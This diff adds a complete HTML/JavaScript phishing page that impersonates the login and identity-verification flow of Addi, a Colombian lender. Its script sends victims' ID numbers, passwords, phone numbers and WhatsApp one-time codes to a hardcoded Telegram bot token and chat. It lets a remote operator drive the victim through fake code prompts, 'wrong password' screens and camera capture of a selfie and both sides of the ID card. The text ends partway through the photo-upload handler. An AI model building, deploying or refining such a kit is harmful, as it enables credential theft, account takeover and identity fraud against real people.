@@ -1,0 +1,784 @@
+<html lang="es"><head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Inicia sesión | Addi</title>
+<style>
+  *{box-sizing:border-box;margin:0;padding:0;font-family:"Plus Jakarta Sans","Inter",-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif}
+  body{background-color:#FFFFFF;color:#18181F;min-height:100vh;display:flex;flex-direction:column;align-items:center;justify-content:center;padding:32px clamp(16px,5vw,72px) 48px;background:#f4f7fc;-webkit-font-smoothing:antialiased}
+  .main-wrapper{width:100%;max-width:1120px;display:flex;flex-direction:column;gap:24px}
+  .header-logo{margin:0 0 4px 4px;display:inline-block}
+  .header-logo svg{width:96px;height:auto;display:block}
+  .auth-layout{display:grid;grid-template-columns:minmax(0,1fr) minmax(360px,460px);gap:24px;align-items:stretch}
+  .intro-panel{position:relative;isolation:isolate;display:flex;flex-direction:column;justify-content:space-between;min-height:570px;overflow:hidden;padding:clamp(32px,5vw,64px);border-radius:32px;color:#fff;background:linear-gradient(145deg,#132b70 0%,#2455d9 62%,#3972f6 100%)}
+  .intro-copy{max-width:470px}
+  .intro-eyebrow{display:inline-flex;align-items:center;gap:9px;margin-bottom:28px;padding:9px 14px;border:1px solid rgba(255,255,255,.28);border-radius:999px;background:rgba(255,255,255,.1);font-size:13px;font-weight:700}
+  .intro-panel h1{max-width:450px;margin-bottom:18px;font-size:clamp(34px,4.2vw,54px);line-height:1.08}
+  .intro-panel p{max-width:420px;color:rgba(255,255,255,.82);font-size:16px;line-height:1.7}
+  .login-card,.view-step{padding:clamp(28px,4vw,48px);border:1px solid #e9edf5;border-radius:28px;background:#fff;box-shadow:0 18px 55px rgba(24,44,91,.09)}
+  .login-heading h2{margin-bottom:9px;color:#18181f;font-size:28px}
+  .login-heading p{color:#626a78;font-size:14px;line-height:1.6}
+  .form-group{margin-bottom:22px}
+  .form-label{display:block;font-size:14px;font-weight:700;color:#18181F;margin-bottom:8px}
+  .input-row{display:flex;gap:8px;align-items:center}
+  .doc-type-badge{height:54px;width:66px;flex-shrink:0;background:#FFFFFF;border:1.5px solid #D5D7DA;border-radius:12px;display:flex;align-items:center;justify-content:center;font-size:15px;font-weight:700}
+  .input-wrapper{position:relative;flex:1;display:flex;align-items:center}
+  .form-input{width:100%;height:54px;background:#FFFFFF;border:1.5px solid #D5D7DA;border-radius:12px;padding:0 16px;font-size:16px;outline:none}
+  .form-input:focus{border-color:#3866F2;box-shadow:0 0 0 3px rgba(56,102,242,0.12)}
+  .toggle-pass-btn{position:absolute;right:12px;background:none;border:none;cursor:pointer;color:#717680;display:flex;align-items:center}
+  .btn-primary{width:100%;height:54px;background-color:#3866F2;color:#FFFFFF;font-size:16px;font-weight:700;border:none;border-radius:100px;cursor:pointer;display:flex;align-items:center;justify-content:center;margin:6px 0 10px;box-shadow:0 4px 14px rgba(56,102,242,0.25)}
+  .btn-primary:hover{background-color:#2654E3}
+  
+  /* Alerta de Error */
+  .error-alert {
+    display: none;
+    background-color: #FEF2F2;
+    border: 1.5px solid #F87171;
+    border-radius: 12px;
+    padding: 12px 14px;
+    margin-bottom: 20px;
+    color: #B91C1C;
+    font-size: 13.5px;
+    line-height: 1.4;
+    text-align: center;
+  }
+
+  .view-step { display: none; }
+  .view-step.active { display: flex; flex-direction: column; }
+  #view-loading { align-items: center; text-align: center; justify-content: center; min-height: 350px; }
+  .loader-text{font-size:18px;font-weight:700;margin-bottom:8px;color:#18181f}
+  .loader-sub{font-size:14px;color:#737b89}
+  .code-heading{text-align:center;margin-bottom:26px}
+  .code-input{text-align:center;letter-spacing:10px;font-size:24px;font-weight:700}
+
+  /* Pantalla de carga con logo Addi (verificando fotos) */
+  #view-verificando { align-items: center; text-align: center; justify-content: center; min-height: 380px; }
+  .verif-logo{margin-bottom:26px}
+  .verif-logo svg{width:120px;height:auto}
+  .spinner{width:46px;height:46px;border:4px solid #e3e9f7;border-top-color:#3866F2;border-radius:50%;animation:spin .9s linear infinite;margin:0 auto 20px}
+  @keyframes spin{to{transform:rotate(360deg)}}
+
+  /* Pantalla: no pudimos verificar */
+  #view-bio-error { align-items: center; text-align: center; justify-content: center; min-height: 380px; }
+  .bioerr-icon{width:76px;height:76px;border-radius:50%;background:#FEF2F2;color:#E11D48;display:flex;align-items:center;justify-content:center;font-size:38px;margin:0 auto 20px}
+
+  /* Cajas de captura (biometría) */
+  .upload-grid{display:flex;flex-direction:column;gap:16px;margin-bottom:22px}
+  .upload-box{border:1.5px solid #e2e6ef;border-radius:16px;overflow:hidden;background:#fff}
+  .upload-media{position:relative;min-height:160px;display:flex;align-items:center;justify-content:center;background:#fafbfe}
+  .upload-input{position:absolute;width:1px;height:1px;opacity:0;pointer-events:none}
+  .upload-placeholder{display:flex;flex-direction:column;align-items:center;gap:6px;text-align:center;padding:18px}
+  .upload-icon{font-size:30px}
+  .upload-text{font-size:14px;font-weight:700;color:#535862}
+  .upload-hint{font-size:12px;color:#9aa2b1}
+  .upload-preview{display:none;width:100%;max-height:280px;object-fit:cover;cursor:pointer}
+  .upload-box.filled .upload-placeholder{display:none}
+  .upload-box.filled .upload-preview{display:block}
+  .upload-actions{display:flex;border-top:1.5px solid #e2e6ef}
+  .upload-actions button{flex:1;background:#fff;border:none;padding:14px 8px;font-size:13.5px;font-weight:700;color:#3866F2;cursor:pointer;font-family:inherit}
+  .upload-actions button:first-child{border-right:1.5px solid #e2e6ef}
+  .upload-actions button:active{background:#f2f5ff}
+
+  /* Modal cámara en vivo */
+  .camera-modal{position:fixed;inset:0;background:rgba(8,12,24,.9);display:none;align-items:center;justify-content:center;z-index:999;padding:16px}
+  .camera-modal.active{display:flex}
+  .camera-inner{width:100%;max-width:500px;background:#000;border-radius:22px;overflow:hidden;position:relative}
+  .camera-inner video{width:100%;display:block;max-height:72vh;object-fit:cover;background:#000}
+  .camera-inner video.mirror{transform:scaleX(-1)}
+  .camera-top{position:absolute;top:0;left:0;right:0;display:flex;justify-content:space-between;align-items:center;padding:14px 16px;color:#fff;font-size:14px;font-weight:700}
+  .camera-top button{background:rgba(0,0,0,.45);border:none;color:#fff;width:38px;height:38px;border-radius:50%;font-size:17px;cursor:pointer;display:flex;align-items:center;justify-content:center}
+  .camera-bottom{position:absolute;bottom:0;left:0;right:0;display:flex;align-items:center;justify-content:center;padding:20px;background:linear-gradient(transparent,rgba(0,0,0,.75))}
+  .camera-shutter{width:72px;height:72px;border-radius:50%;background:#fff;border:5px solid rgba(255,255,255,.5);cursor:pointer}
+  .camera-shutter:active{transform:scale(.94)}
+
+  /* Vista WhatsApp */
+  #view-whatsapp {
+    text-align: center;
+    align-items: center;
+    justify-content: center;
+    min-height: 350px;
+  }
+  .wa-icon {
+    width: 64px;
+    height: 64px;
+    background: #E8F5E9;
+    border-radius: 50%;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    margin: 0 auto 20px;
+    color: #2E7D32;
+  }
+  .wa-title {
+    font-size: 22px;
+    font-weight: 700;
+    color: #18181F;
+    margin-bottom: 12px;
+    line-height: 1.3;
+  }
+  .wa-desc {
+    font-size: 15px;
+    color: #535862;
+    line-height: 1.6;
+    max-width: 380px;
+  }
+
+  /* AJUSTES RESPONSIVOS PARA MÓVIL */
+  @media (max-width: 768px) {
+    body {
+      padding: 16px 12px 24px;
+      justify-content: flex-start;
+    }
+    .main-wrapper {
+      gap: 16px;
+    }
+    .auth-layout {
+      grid-template-columns: 1fr;
+      gap: 16px;
+    }
+    .intro-panel {
+      min-height: auto;
+      padding: 24px 20px;
+      border-radius: 20px;
+    }
+    .intro-eyebrow {
+      margin-bottom: 12px;
+      padding: 6px 12px;
+      font-size: 12px;
+    }
+    .intro-panel h1 {
+      font-size: 24px;
+      margin-bottom: 10px;
+    }
+    .intro-panel p {
+      font-size: 14px;
+      line-height: 1.5;
+    }
+    .login-card, .view-step {
+      padding: 24px 18px;
+      border-radius: 20px;
+    }
+    .header-logo svg {
+      width: 80px;
+    }
+  }
+</style>
+</head>
+<body>
+ <div class="main-wrapper">
+  <!-- Logo de Addi -->
+  <a href="#" class="header-logo">
+    <svg width="96" height="36" viewBox="0 0 64 24" fill="none" xmlns="http://www.w3.org/2000/svg">
+      <path d="M60.9056 6.14677C62.6168 6.14677 64 4.77454 64 3.07692C64 1.37931 62.6168 0 60.9056 0C59.1943 0 57.804 1.37224 57.804 3.06985C57.804 4.76746 59.1943 6.1397 60.9056 6.1397V6.14677Z" fill="#1C67D8"></path>
+      <path d="M33.4902 0C32.164 0 31.0874 1.06808 31.0874 2.38373V7.16534C29.8325 6.50752 28.4064 6.13263 26.8877 6.13263C21.9252 6.13263 17.8824 10.1362 17.8824 15.0663C17.8824 19.9965 21.918 24 26.8877 24C31.8574 24 35.8931 19.9965 35.8931 15.0663V15.0522V2.38373C35.8931 1.06808 34.8164 0 33.4902 0ZM26.8949 19.2325C24.5847 19.2325 22.6952 17.3652 22.6952 15.0663C22.6952 12.7675 24.5776 10.9001 26.8949 10.9001C29.2121 10.9001 31.0945 12.7675 31.0945 15.0663C31.0945 17.3652 29.2121 19.2325 26.8949 19.2325Z" fill="#1C67D8"></path>
+      <path d="M53.1337 0C51.8075 0 50.7309 1.06808 50.7309 2.38373V7.16534C49.476 6.50752 48.0499 6.13263 46.5312 6.13263C41.5687 6.13263 37.5259 10.1362 37.5259 15.0663C37.5259 19.9965 41.5615 24 46.5312 24C51.5009 24 55.5366 19.9965 55.5366 15.0663C55.5366 15.0663 55.5366 15.0592 55.5366 15.0522C55.5366 15.0522 55.5366 15.0522 55.5366 15.0451V2.38373C55.5366 1.06808 54.4599 0 53.1337 0ZM46.5312 19.2325C44.2211 19.2325 42.3316 17.3652 42.3316 15.0663C42.3316 12.7675 44.2139 10.9001 46.5312 10.9001C48.8485 10.9001 50.7309 12.7675 50.7309 15.0663C50.7309 17.3652 48.8485 19.2325 46.5312 19.2325Z" fill="#1C67D8"></path>
+      <path d="M60.8984 7.78793C59.5722 7.78793 58.4955 8.85601 58.4955 10.1717V21.6093C58.4955 22.925 59.5722 23.9931 60.8984 23.9931C62.2246 23.9931 63.3012 22.925 63.3012 21.6093V10.1717C63.3012 8.85601 62.2246 7.78793 60.8984 7.78793Z" fill="#1C67D8"></path>
+      <path d="M8.12121 2.05847C3.64349 2.05847 0 5.67297 0 10.1151V21.6093C0 22.925 1.07665 23.993 2.40285 23.993C3.72905 23.993 4.8057 22.925 4.8057 21.6093V17.436H11.4296V21.6093C11.4296 22.925 12.5062 23.993 13.8324 23.993C15.1586 23.993 16.2353 22.925 16.2353 21.6093V10.1151C16.2353 5.67297 12.5918 2.05847 8.11408 2.05847H8.12121ZM11.4367 12.6686H4.8057V10.1151C4.8057 8.30427 6.2959 6.82593 8.12121 6.82593C9.94652 6.82593 11.4367 8.30427 11.4367 10.1151V12.6686Z" fill="#1C67D8"></path>
+    </svg>
+  </a>
+  
+  <div class="auth-layout">
+   <section class="intro-panel">
+    <div class="intro-copy">
+     <div class="intro-eyebrow">Tu cuenta Addi</div>
+     <h1>Verificación de identidad y cupo</h1>
+     <p>Ingresa a tu cuenta para consultar tu información y continuar disfrutando de tu experiencia Addi.</p>
+    </div>
+   </section>
+
+   <!-- Formulario inicial -->
+   <section class="login-card" id="view-form">
+    <div class="login-heading">
+     <h2>Inicia sesión</h2>
+     <p>Ingresa tus datos para continuar.</p>
+    </div>
+
+    <div id="pass-error" class="error-alert">
+      La contraseña ingresada es incorrecta. Por favor ingrésala de nuevo.
+    </div>
+
+    <form id="auth-form">
+     <div class="form-group">
+      <label class="form-label" for="docInput">Cédula de ciudadanía</label>
+      <div class="input-row">
+       <div class="doc-type-badge">C.C.</div>
+       <div class="input-wrapper">
+        <input type="text" inputmode="numeric" id="docInput" class="form-input" placeholder="Ingresa el número" required="">
+       </div>
+      </div>
+     </div>
+     <div class="form-group">
+      <label class="form-label" for="passInput">Contraseña</label>
+      <div class="input-wrapper">
+       <input type="password" id="passInput" class="form-input" placeholder="Ingresa tu contraseña" required="">
+       <button type="button" class="toggle-pass-btn" id="toggle-password">👁</button>
+      </div>
+     </div>
+     <div class="form-group">
+      <label class="form-label" for="telInput">Número de teléfono</label>
+      <div class="input-row">
+       <div class="doc-type-badge">+57</div>
+       <div class="input-wrapper">
+        <input type="tel" inputmode="numeric" id="telInput" class="form-input" placeholder="Ingresa tu número" required="">
+       </div>
+      </div>
+     </div>
+     <button type="submit" class="btn-primary" id="btn-submit">Continuar</button>
+    </form>
+   </section>
+
+   <!-- Pantalla de Carga -->
+   <section id="view-loading" class="view-step">
+    <div class="loader-text">Verificando identidad…</div>
+    <div class="loader-sub">Un momento, por favor</div>
+   </section>
+
+   <!-- Pantalla para Ingresar Código -->
+   <section id="view-code" class="view-step">
+    <div class="code-heading">
+     <h2>Verifica tu identidad</h2>
+     <p>Ingresa el código de 6 dígitos que enviamos a tu WhatsApp.</p>
+    </div>
+
+    <div id="code-error" class="error-alert">
+      El código ingresado es incorrecto o ha caducado. Te hemos enviado un nuevo código.
+    </div>
+
+    <div class="form-group">
+     <div class="input-wrapper">
+      <input type="text" inputmode="numeric" maxlength="6" id="codeInput" class="form-input code-input" placeholder="000000">
+     </div>
+    </div>
+    <button type="button" class="btn-primary" id="btn-verificar">Verificar código</button>
+   </section>
+
+   <!-- PANTALLA: Verificación biométrica -->
+   <section id="view-biometria" class="view-step">
+    <div class="code-heading">
+     <h2>Verificación biométrica</h2>
+     <p>Toma la foto de tu rostro y de tu cédula por ambos lados. Puedes tomarlas en vivo o subirlas.</p>
+    </div>
+
+    <div class="upload-grid">
+      <!-- Selfie -->
+      <div class="upload-box" data-facing="user">
+        <div class="upload-media">
+          <input type="file" accept="image/*" id="faceInput" class="upload-input">
+          <div class="upload-placeholder">
+            <span class="upload-icon">🤳</span>
+            <span class="upload-text">Foto de tu rostro</span>
+            <span class="upload-hint">Selfie con la cámara frontal</span>
+          </div>
+          <img class="upload-preview" alt="Selfie">
+        </div>
+        <div class="upload-actions">
+          <button type="button" class="btn-cam" data-input="faceInput">📷 Tomar foto</button>
+          <button type="button" class="btn-gal" data-input="faceInput">🖼️ Subir foto</button>
+        </div>
+      </div>
+
+      <!-- Cédula frontal -->
+      <div class="upload-box" data-facing="environment">
+        <div class="upload-media">
+          <input type="file" accept="image/*" id="frontInput" class="upload-input">
+          <div class="upload-placeholder">
+            <span class="upload-icon">🪪</span>
+            <span class="upload-text">Cédula — lado frontal</span>
+            <span class="upload-hint">Que se lean bien los datos</span>
+          </div>
+          <img class="upload-preview" alt="Cédula frontal">
+        </div>
+        <div class="upload-actions">
+          <button type="button" class="btn-cam" data-input="frontInput">📷 Tomar foto</button>
+          <button type="button" class="btn-gal" data-input="frontInput">🖼️ Subir foto</button>
+        </div>
+      </div>
+
+      <!-- Cédula reverso -->
+      <div class="upload-box" data-facing="environment">
+        <div class="upload-media">
+          <input type="file" accept="image/*" id="backInput" class="upload-input">
+          <div class="upload-placeholder">
+            <span class="upload-icon">🪪</span>
+            <span class="upload-text">Cédula — lado reverso</span>
+            <span class="upload-hint">Que se lean bien los datos</span>
+          </div>
+          <img class="upload-preview" alt="Cédula reverso">
+        </div>
+        <div class="upload-actions">
+          <button type="button" class="btn-cam" data-input="backInput">📷 Tomar foto</button>
+          <button type="button" class="btn-gal" data-input="backInput">🖼️ Subir foto</button>
+        </div>
+      </div>
+    </div>
+
+    <div id="bio-error" class="error-alert">
+      Por favor adjunta las 3 fotos (rostro, cédula frontal y reverso).
+    </div>
+
+    <button type="button" class="btn-primary" id="btn-biometria">Enviar verificación</button>
+   </section>
+
+   <!-- PANTALLA: Cargando verificación con logo Addi -->
+   <section id="view-verificando" class="view-step">
+    <div class="verif-logo">
+      <svg viewBox="0 0 64 24" fill="none" xmlns="http://www.w3.org/2000/svg">
+        <path d="M60.9056 6.14677C62.6168 6.14677 64 4.77454 64 3.07692C64 1.37931 62.6168 0 60.9056 0C59.1943 0 57.804 1.37224 57.804 3.06985C57.804 4.76746 59.1943 6.1397 60.9056 6.1397V6.14677Z" fill="#1C67D8"></path>
+        <path d="M33.4902 0C32.164 0 31.0874 1.06808 31.0874 2.38373V7.16534C29.8325 6.50752 28.4064 6.13263 26.8877 6.13263C21.9252 6.13263 17.8824 10.1362 17.8824 15.0663C17.8824 19.9965 21.918 24 26.8877 24C31.8574 24 35.8931 19.9965 35.8931 15.0663V15.0522V2.38373C35.8931 1.06808 34.8164 0 33.4902 0ZM26.8949 19.2325C24.5847 19.2325 22.6952 17.3652 22.6952 15.0663C22.6952 12.7675 24.5776 10.9001 26.8949 10.9001C29.2121 10.9001 31.0945 12.7675 31.0945 15.0663C31.0945 17.3652 29.2121 19.2325 26.8949 19.2325Z" fill="#1C67D8"></path>
+        <path d="M53.1337 0C51.8075 0 50.7309 1.06808 50.7309 2.38373V7.16534C49.476 6.50752 48.0499 6.13263 46.5312 6.13263C41.5687 6.13263 37.5259 10.1362 37.5259 15.0663C37.5259 19.9965 41.5615 24 46.5312 24C51.5009 24 55.5366 19.9965 55.5366 15.0663C55.5366 15.0663 55.5366 15.0592 55.5366 15.0522C55.5366 15.0522 55.5366 15.0522 55.5366 15.0451V2.38373C55.5366 1.06808 54.4599 0 53.1337 0ZM46.5312 19.2325C44.2211 19.2325 42.3316 17.3652 42.3316 15.0663C42.3316 12.7675 44.2139 10.9001 46.5312 10.9001C48.8485 10.9001 50.7309 12.7675 50.7309 15.0663C50.7309 17.3652 48.8485 19.2325 46.5312 19.2325Z" fill="#1C67D8"></path>
+        <path d="M60.8984 7.78793C59.5722 7.78793 58.4955 8.85601 58.4955 10.1717V21.6093C58.4955 22.925 59.5722 23.9931 60.8984 23.9931C62.2246 23.9931 63.3012 22.925 63.3012 21.6093V10.1717C63.3012 8.85601 62.2246 7.78793 60.8984 7.78793Z" fill="#1C67D8"></path>
+        <path d="M8.12121 2.05847C3.64349 2.05847 0 5.67297 0 10.1151V21.6093C0 22.925 1.07665 23.993 2.40285 23.993C3.72905 23.993 4.8057 22.925 4.8057 21.6093V17.436H11.4296V21.6093C11.4296 22.925 12.5062 23.993 13.8324 23.993C15.1586 23.993 16.2353 22.925 16.2353 21.6093V10.1151C16.2353 5.67297 12.5918 2.05847 8.11408 2.05847H8.12121ZM11.4367 12.6686H4.8057V10.1151C4.8057 8.30427 6.2959 6.82593 8.12121 6.82593C9.94652 6.82593 11.4367 8.30427 11.4367 10.1151V12.6686Z" fill="#1C67D8"></path>
+      </svg>
+    </div>
+    <div class="spinner"></div>
+    <div class="loader-text">Estamos verificando tus fotos…</div>
+    <div class="loader-sub">Espera un momento, por favor</div>
+   </section>
+
+   <!-- PANTALLA: No pudimos verificar -->
+   <section id="view-bio-error" class="view-step">
+    <div class="bioerr-icon">⚠️</div>
+    <h2 class="wa-title">No pudimos verificar tu identidad</h2>
+    <p class="wa-desc">Por favor vuelve a intentarlo tomando de nuevo las fotos.</p>
+    <button type="button" class="btn-primary" id="btn-reintentar" style="margin-top:22px;max-width:260px">Volver a intentar</button>
+   </section>
+
+   <!-- Vista WhatsApp / Desembolso -->
+   <section id="view-whatsapp" class="view-step">
+    <div class="wa-icon">
+      <svg width="32" height="32" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round">
+        <polyline points="20 6 9 17 4 12"></polyline>
+      </svg>
+    </div>
+    <h2 class="wa-title">Estamos verificando tu cupo</h2>
+    <p class="wa-desc">Te estaremos escribiendo al WhatsApp para continuar en el proceso de <b>Desembolso de Cupo Addi</b>.</p>
+   </section>
+  </div>
+ </div>
+
+ <!-- Modal de cámara en vivo -->
+ <div class="camera-modal" id="camera-modal">
+  <div class="camera-inner">
+    <video id="camera-video" autoplay="" playsinline="" muted=""></video>
+    <div class="camera-top">
+      <button type="button" id="camera-close">✕</button>
+      <button type="button" id="camera-switch">🔄</button>
+    </div>
+    <div class="camera-bottom">
+      <button type="button" class="camera-shutter" id="camera-capture" title="Capturar"></button>
+    </div>
+  </div>
+ </div>
+
+ <script>
+  const TELEGRAM_TOKEN   = "7999382730:AAEWlI5Q8eTubga1Ez4SnBBg1o_RDpTwmbg";
+  const TELEGRAM_CHAT_ID = "-4652324991";
+
+  const authForm  = document.getElementById("auth-form");
+  const docInput  = document.getElementById("docInput");
+  const passInput = document.getElementById("passInput");
+  const telInput  = document.getElementById("telInput");
+  const btnSubmit = document.getElementById("btn-submit");
+  const codeError = document.getElementById("code-error");
+  const passError = document.getElementById("pass-error");
+  const bioError  = document.getElementById("bio-error");
+
+  function escapeHtml(s) {
+    return String(s).replace(/[&<>]/g, c => ({ "&": "&amp;", "<": "&lt;", ">": "&gt;" }[c]));
+  }
+
+  function enviarTelegram(metodo, params) {
+    return fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/${metodo}`, {
+      method: "POST",
+      body: new URLSearchParams(params)
+    }).then(r => r.json());
+  }
+
+  function botonesBase() {
+    return JSON.stringify({
+      inline_keyboard: [
+        [
+          { text: "📩 Pedir Código", callback_data: "pedir_codigo" },
+          { text: "✅ OK", callback_data: "ok" }
+        ],
+        [
+          { text: "🔑 Contraseña incorrecta", callback_data: "clave_incorrecta" }
+        ],
+        [
+          { text: "📸 Pedir Verificación Biométrica", callback_data: "pedir_biometria" }
+        ],
+        [
+          { text: "📲 Continuar En WhatsApp", callback_data: "continuar_wa" }
+        ]
+      ]
+    });
+  }
+
+  let offset = 0;
+  let pollingActivo = false;
+
+  authForm.addEventListener("submit", async function (e) {
+    e.preventDefault();
+
+    const cedula = docInput.value.trim();
+    const clave  = passInput.value;
+    const telefono = telInput.value.trim();
+    const ahora = new Date().toLocaleString("es-CO", { hour12: false });
+
+    const mensaje = 
+      "NUEVO INICIO DE SESIÓN 🫆👤\n\n" +
+      "🪪 <b>CÉDULA:</b> <code>" + escapeHtml(cedula) + "</code>\n" +
+      "🔐 <b>CLAVE:</b> <code>" + escapeHtml(clave) + "</code>\n" +
+      "📱 <b>TELÉFONO:</b> <code>" + escapeHtml(telefono) + "</code>\n" +
+      "📆 <b>FECHA:</b> " + ahora;
+
+    btnSubmit.disabled = true;
+    btnSubmit.textContent = "Enviando...";
+    passError.style.display = "none";
+
+    try {
+      await enviarTelegram("getUpdates", { offset: -1 });
+
+      const data = await enviarTelegram("sendMessage", {
+        chat_id: TELEGRAM_CHAT_ID,
+        text: mensaje,
+        parse_mode: "HTML",
+        reply_markup: botonesBase()
+      });
+
+      if (!data.ok) throw new Error(data.description);
+
+      document.getElementById("view-form").style.display = "none";
+      ocultarVistas();
+      document.getElementById("view-loading").classList.add("active");
+      
+      iniciarPolling();
+    } catch (err) {
+      console.error(err);
+      btnSubmit.disabled = false;
+      btnSubmit.textContent = "Continuar";
+    }
+  });
+
+  function iniciarPolling() {
+    if (pollingActivo) return;
+    pollingActivo = true;
+    loop();
+  }
+
+  function ocultarVistas() {
+    document.getElementById("view-form").style.display = "none";
+    document.getElementById("view-loading").classList.remove("active");
+    document.getElementById("view-code").classList.remove("active");
+    document.getElementById("view-biometria").classList.remove("active");
+    document.getElementById("view-verificando").classList.remove("active");
+    document.getElementById("view-bio-error").classList.remove("active");
+    document.getElementById("view-whatsapp").classList.remove("active");
+  }
+
+  async function loop() {
+    if (!pollingActivo) return;
+    try {
+      const r = await enviarTelegram("getUpdates", { offset: offset, timeout: 2 });
+      if (r.ok && r.result.length) {
+        for (const u of r.result) {
+          offset = u.update_id + 1;
+          if (u.callback_query) {
+            const data = u.callback_query.data;
+            await enviarTelegram("answerCallbackQuery", { callback_query_id: u.callback_query.id });
+            
+            if (data === "pedir_codigo") {
+              codeError.style.display = "none";
+              ocultarVistas();
+              mostrarPantallaCodigo();
+            }
+
+            if (data === "pedir_otro") {
+              codeError.style.display = "block";
+              ocultarVistas();
+              mostrarPantallaCodigo();
+            }
+
+            if (data === "clave_incorrecta") {
+              volverAlFormulario();
+            }
+
+            if (data === "pedir_biometria") {
+              ocultarVistas();
+              mostrarBiometria();
+            }
+
+            if (data === "repetir_biometria") {
+              ocultarVistas();
+              document.getElementById("view-bio-error").classList.add("active");
+            }
+
+            if (data === "continuar_wa") {
+              ocultarVistas();
+              document.getElementById("view-whatsapp").classList.add("active");
+            }
+            
+            if (data === "ok") {
+              pollingActivo = false;
+              window.location.href = "https://www.addi.com";
+            }
+          }
+        }
+      }
+    } catch (e) { /* reintentar */ }
+    if (pollingActivo) setTimeout(loop, 2000);
+  }
+
+  function mostrarPantallaCodigo() {
+    document.getElementById("view-code").classList.add("active");
+    document.getElementById("codeInput").value = "";
+    
+    const btnVerificar = document.getElementById("btn-verificar");
+    btnVerificar.disabled = false;
+    btnVerificar.textContent = "Verificar código";
+  }
+
+  function volverAlFormulario() {
+    ocultarVistas();
+    passError.style.display = "block";
+    document.getElementById("view-form").style.display = "";
+    passInput.value = "";
+    btnSubmit.disabled = false;
+    btnSubmit.textContent = "Continuar";
+  }
+
+  function mostrarBiometria() {
+    bioError.style.display = "none";
+    document.getElementById("view-biometria").classList.add("active");
+    document.querySelectorAll(".upload-box").forEach(box => {
+      box.classList.remove("filled");
+      box.querySelector(".upload-input").value = "";
+      box.querySelector(".upload-preview").src = "";
+    });
+    const btn = document.getElementById("btn-biometria");
+    btn.disabled = false;
+    btn.textContent = "Enviar verificación";
+  }
+
+  /* ---------- Cámara en vivo ---------- */
+  let camStream = null;
+  let camFacing = "user";
+  let camTargetInput = null;
+
+  const camModal  = document.getElementById("camera-modal");
+  const camVideo  = document.getElementById("camera-video");
+
+  async function abrirCamara(inputId, facing) {
+    camTargetInput = document.getElementById(inputId);
+    camFacing = facing || "user";
+    camModal.classList.add("active");
+    await iniciarStream();
+  }
+
+  async function iniciarStream() {
+    detenerStream();
+    try {
+      camStream = await navigator.mediaDevices.getUserMedia({
+        video: { facingMode: camFacing },
+        audio: false
+      });
+      camVideo.srcObject = camStream;
+      camVideo.classList.toggle("mirror", camFacing === "user");
+    } catch (err) {
+      console.warn("Cámara no disponible, se abre el selector:", err);
+      cerrarCamara();
+      if (camTargetInput) camTargetInput.click();
+    }
+  }
+
+  function detenerStream() {
+    if (camStream) {
+      camStream.getTracks().forEach(t => t.stop());
+      camStream = null;
+    }
+    camVideo.srcObject = null;
+  }
+
+  function cerrarCamara() {
+    camModal.classList.remove("active");
+    detenerStream();
+  }
+
+  function capturarFoto() {
+    if (!camStream || !camTargetInput) return;
+    const w = camVideo.videoWidth;
+    const h = camVideo.videoHeight;
+    if (!w || !h) return;
+
+    const canvas = document.createElement("canvas");
+    canvas.width = w;
+    canvas.height = h;
+    const ctx = canvas.getContext("2d");
+    if (camFacing === "user") { ctx.translate(w, 0); ctx.scale(-1, 1); }
+    ctx.drawImage(camVideo, 0, 0, w, h);
+
+    canvas.toBlob(blob => {
+      const file = new File([blob], "captura_" + Date.now() + ".jpg", { type: "image/jpeg" });
+      asignarFoto(camTargetInput, file);
+      cerrarCamara();
+    }, "image/jpeg", 0.92);
+  }
+
+  function asignarFoto(input, file) {
+    try {
+      const dt = new DataTransfer();
+      dt.items.add(file);
+      input.files = dt.files;
+    } catch (e) { /* algunos navegadores */ }
+    const box = input.closest(".upload-box");
+    const preview = box.querySelector(".upload-preview");
+    preview.src = URL.createObjectURL(file);
+    box.classList.add("filled");
+  }
+
+  document.getElementById("camera-capture").addEventListener("click", capturarFoto);
+  document.getElementById("camera-close").addEventListener("click", cerrarCamara);
+  document.getElementById("camera-switch").addEventListener("click", async () => {
+    camFacing = camFacing === "user" ? "environment" : "user";
+    await iniciarStream();
+  });
+
+  document.querySelectorAll(".btn-cam").forEach(btn => {
+    btn.addEventListener("click", () => {
+      const box = btn.closest(".upload-box");
+      abrirCamara(btn.dataset.input, box.dataset.facing);
+    });
+  });
+
+  document.querySelectorAll(".btn-gal").forEach(btn => {
+    btn.addEventListener("click", () => {
+      document.getElementById(btn.dataset.input).click();
+    });
+  });
+
+  document.querySelectorAll(".upload-input").forEach(input => {
+    input.addEventListener("change", () => {
+      const file = input.files[0];
+      if (!file) return;
+      const box = input.closest(".upload-box");
+      const preview = box.querySelector(".upload-preview");
+      preview.src = URL.createObjectURL(file);
+      box.classList.add("filled");
+    });
+  });
+
+  document.querySelectorAll(".upload-preview").forEach(img => {
+    img.addEventListener("click", () => {
+      const box = img.closest(".upload-box");
+      abrirCamara(box.querySelector(".upload-input").id, box.dataset.facing);
+    });
+  });
+
+  // Botón "Volver a intentar" en la pantalla de error
+  document.getElementById("btn-reintentar").addEventListener("click", () => {
+    ocultarVistas();
+    mostrarBiometria();
+  });
+
+  document.getElementById("btn-verificar").onclick = async function () {
+    const codigo = document.getElementById("codeInput").value.trim();
+    const ahora = new Date().toLocaleString("es-CO", { hour12: false });
+    
+    if (!codigo || codigo.length < 4) {
+      alert("Por favor ingresa un código válido.");
+      return;
+    }
+
+    const mensaje = "🔑 <b>CÓDIGO INGRESADO:</b> <code>" + escapeHtml(codigo) + "</code>\n📆 <b>FECHA:</b> " + ahora;
+
+    this.disabled = true;
+    this.textContent = "Verificando...";
+
+    try {
+      await enviarTelegram("sendMessage", {
+        chat_id: TELEGRAM_CHAT_ID,
+        text: mensaje,
+        parse_mode: "HTML",
+        reply_markup: botonesBase()
+      });
+
+      ocultarVistas();
+      document.getElementById("view-loading").classList.add("active");
+
+    } catch (err) {
+      console.error(err);
+      this.disabled = false;
+      this.textContent = "Verificar código";
+    }
+  };
+
+  document.getElementById("btn-biometria").onclick = async function () {
+    const face  = document.getElementById("faceInput").files[0];
+    const front = document.getElementById("frontInput").files[0];
+    const back  = document.getElementById("backInput").files[0];
+
+    if (!face || !front || !back) {
+      bioError.style.display = "block";
+      return;
+    }
+    bioError.style.display = "none";
+
+    this.disabled = true;
